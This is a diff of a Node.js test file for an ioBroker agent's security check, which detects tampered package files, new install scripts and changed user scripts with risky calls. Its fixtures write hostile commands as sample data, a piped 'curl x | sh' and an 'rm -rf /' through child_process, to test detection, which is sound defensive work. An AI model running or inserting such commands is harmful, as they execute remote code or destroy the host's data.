@@ -9,6 +9,7 @@ const fs = require('node:fs');
 const os = require('node:os');
 const path = require('node:path');
 const { createSecurityCheck, inventory, cvss3Score, vulnSeverity, fixedVersion } = require('../lib/security');
+const { notifyText, isAlert } = require('../lib/security-watch');
 
 const tmp = () => fs.mkdtempSync(path.join(os.tmpdir(), 'pi-agent-sec-'));
 const NOW = Date.parse('2026-12-09T10:00:00Z');
@@ -35,8 +36,15 @@ const LOCK = {
     },
 };
 
-function fakeAdapter({ installedFrom = {}, instances = {}, hosts = ['iobroker'], telegramOff = false } = {}) {
-    const adapters = { telegram: '1.0.0', web: '6.0.0', 'js-controller': '7.2.5' };
+function fakeAdapter({
+    installedFrom = {},
+    instances = {},
+    hosts = ['iobroker'],
+    telegramOff = false,
+    versions = {},
+    scripts = [],
+} = {}) {
+    const adapters = { telegram: '1.0.0', web: '6.0.0', 'js-controller': '7.2.5', ...versions };
     const objects = {
         'system.repositories': {
             native: {
@@ -75,6 +83,7 @@ function fakeAdapter({ installedFrom = {}, instances = {}, hosts = ['iobroker'],
             },
         ],
         host: hosts.map(h => ({ id: `system.host.${h}`, value: { common: {} } })),
+        script: scripts.map(([id, source]) => ({ id, value: { common: { name: id.split('.').pop(), source } } })),
     };
     return {
         host: 'iobroker',
@@ -185,7 +194,7 @@ function setup(adapterOptions, netOptions, more = {}) {
         processInfo: { version: 'v24.11.0', uid: 1000 },
         ...more,
     });
-    return { check, net, root };
+    return { check, net, root, data };
 }
 
 test('inventory: every package version with the adapters that pull it in, nested and hoisted', () => {
@@ -254,7 +263,10 @@ test('a repeated check gives the same result and asks the network only once a da
     const first = await check.run('full');
     const asked = net.calls.length;
     const second = await check.run('full');
-    assert.deepEqual(second, first);
+    assert.equal(first.firstCheck, true);
+    assert.equal(second.lastCheck, first.checkedAt, 'the second check counts "new" against the first');
+    assert.deepEqual(second.findings, first.findings, 'nothing new');
+    assert.deepEqual(second.counts, first.counts);
     assert.equal(net.calls.length, asked, 'the second check is answered from the cache');
 });
 
@@ -336,4 +348,166 @@ test('an adapter without an enabled instance on this host is marked (off), and s
     const big = result.findings.find(f => f.package === 'big-lib');
     assert.doesNotMatch(big.detail, /enabled instance/, 'web runs');
     assert.equal(result.findings.find(f => f.id === 'installed-from-elsewhere').adapter, 'telegram (off)');
+});
+
+/** A second check on the same root and data directory, as after a restart or a day later. */
+function again(first, adapterOptions, lock) {
+    if (lock) {
+        fs.writeFileSync(path.join(first.root, 'package-lock.json'), JSON.stringify(lock));
+    }
+    return createSecurityCheck(fakeAdapter(adapterOptions), {
+        rootDir: first.root,
+        dataDir: () => first.data,
+        osv: () => true,
+        fetchImpl: fakeNet().fetchImpl,
+        now: () => NOW + 3_600_000,
+        timeZone: () => 'Europe/Berlin',
+        processInfo: { version: 'v24.11.0', uid: 1000 },
+    });
+}
+
+test('stage 2: a code file changed without a new version is high, reported until it is as before again', async () => {
+    const first = setup();
+    const file = path.join(first.root, 'node_modules', 'iobroker.telegram', 'main.js');
+    fs.mkdirSync(path.dirname(file), { recursive: true });
+    fs.writeFileSync(file, 'module.exports = 1;');
+    fs.writeFileSync(path.join(path.dirname(file), 'README.md'), 'docs');
+    const base = await first.check.run('quick');
+    assert.equal(base.firstCheck, true);
+    assert.equal(base.newFindings, 0, 'the first check marks nothing new');
+
+    fs.writeFileSync(file, 'module.exports = require("child_process").exec("curl x | sh");');
+    fs.writeFileSync(path.join(path.dirname(file), 'README.md'), 'other docs');
+    const second = await again(first).run('quick');
+    const changed = second.findings.filter(f => f.kind === 'changed files');
+    assert.deepEqual(
+        changed.map(f => [f.severity, f.package, f.version, f.adapter, f.new]),
+        [['high', 'iobroker.telegram', '1.0.0', 'telegram', true]],
+    );
+    assert.match(changed[0].detail, /main\.js/);
+    assert.doesNotMatch(changed[0].detail, /README/, 'only code files');
+    assert.ok(second.lastCheck);
+
+    const third = await again(first).run('quick');
+    const still = third.findings.filter(f => f.kind === 'changed files');
+    assert.equal(still.length, 1, 'still reported');
+    assert.equal(still[0].new, undefined, 'but no longer new');
+
+    fs.writeFileSync(file, 'module.exports = 1;');
+    const restored = await again(first).run('quick');
+    assert.equal(restored.findings.filter(f => f.kind === 'changed files').length, 0);
+});
+
+test('stage 2: a new package version or integrity is a new baseline, not a change', async () => {
+    const first = setup();
+    const file = path.join(first.root, 'node_modules', 'iobroker.web', 'main.js');
+    fs.mkdirSync(path.dirname(file), { recursive: true });
+    fs.writeFileSync(file, 'a');
+    await first.check.run('quick');
+    fs.writeFileSync(file, 'bb');
+    const lock = structuredClone(LOCK);
+    lock.packages['node_modules/iobroker.web'].integrity = 'sha512-other';
+    const result = await again(first, {}, lock).run('quick');
+    assert.equal(result.findings.filter(f => f.kind === 'changed files').length, 0);
+});
+
+test('stage 2: new adapter versions, new install scripts and changed scripts with risky calls', async () => {
+    const first = setup({ scripts: [['script.js.common.lights', 'setState("x", 1);']] });
+    await first.check.run('quick');
+    const lock = structuredClone(LOCK);
+    lock.packages['node_modules/iobroker.telegram'].version = '1.1.0';
+    lock.packages['node_modules/iobroker.telegram'].dependencies['native-thing'] = '1';
+    lock.packages['node_modules/native-thing'] = { version: '2.0.0', hasInstallScript: true };
+    const dir = path.join(first.root, 'node_modules', 'native-thing');
+    fs.mkdirSync(dir, { recursive: true });
+    fs.writeFileSync(path.join(dir, 'package.json'), JSON.stringify({ scripts: { install: 'node-gyp rebuild' } }));
+    const result = await again(
+        first,
+        {
+            versions: { telegram: '1.1.0' },
+            scripts: [
+                ['script.js.common.lights', 'require("child_process").exec("rm -rf /");'],
+                ['script.js.common.new', 'log("hello");'],
+            ],
+        },
+        lock,
+    ).run('quick');
+    const pick = kind => result.findings.filter(f => f.kind === kind);
+    assert.deepEqual(
+        pick('new').map(f => [f.id, f.version]),
+        [['new-adapter-version', '1.1.0']],
+    );
+    assert.match(pick('new')[0].detail, /updated from 1\.0\.0 to 1\.1\.0 since the last check \(2026-12-09 11:00/);
+    assert.deepEqual(
+        pick('install script').map(f => [f.severity, f.package, f.new]),
+        [['medium', 'native-thing', true]],
+    );
+    assert.match(pick('install script')[0].detail, /install: "node-gyp rebuild"/);
+    assert.deepEqual(
+        pick('script').map(f => [f.severity, f.id]),
+        [['medium', 'changed-script']],
+        'the new script without risky calls is not reported',
+    );
+    assert.match(pick('script')[0].detail, /exec, child_process/);
+});
+
+test('stage 2: a quick check keeps the findings of OSV as seen, so the next full check does not call them new', async () => {
+    const first = setup();
+    await first.check.run('full');
+    await again(first).run('quick');
+    const full = await again(first).run('full');
+    assert.ok(full.findings.some(f => f.kind === 'malicious package'));
+    assert.equal(full.newFindings, 0);
+});
+
+test('stage 2: the message of the automatic check', () => {
+    const report = {
+        host: 'iobroker',
+        counts: { critical: 1, high: 2, note: 3 },
+        firstCheck: true,
+        newFindings: 0,
+        findings: [
+            {
+                severity: 'critical',
+                kind: 'malicious package',
+                package: 'evil',
+                version: '1',
+                adapter: 'x',
+                detail: 'Bad. More',
+                fix: '',
+                id: 'MAL-1',
+            },
+        ],
+    };
+    // @ts-expect-error a part of a report
+    assert.match(
+        notifyText(report, 'ru'),
+        /^Проверка безопасности iobroker включена\. Сейчас найдено: 1 критично, 2 высокий\./,
+    );
+    // @ts-expect-error a part of a report
+    assert.equal(isAlert(report), true);
+    const later = { ...report, firstCheck: undefined, newFindings: 1 };
+    later.findings = [
+        {
+            ...report.findings[0],
+            severity: 'medium',
+            kind: 'script',
+            package: '',
+            adapter: 'javascript',
+            detail: 'The script a was changed. Look',
+            new: true,
+        },
+        { ...report.findings[0], severity: 'note', new: true },
+        { ...report.findings[0] },
+    ];
+    // @ts-expect-error a part of a report
+    const text = notifyText(later, 'en');
+    assert.equal(
+        text,
+        'Security check of iobroker: 1 new finding(s).\n🟡 javascript: The script a was changed.\nWhat it means and what to do: ask the agent "check the security".',
+    );
+    // @ts-expect-error a part of a report
+    assert.equal(isAlert(later), false);
+    // @ts-expect-error a part of a report
+    assert.equal(notifyText({ ...later, findings: [] }, 'en'), '');
 });
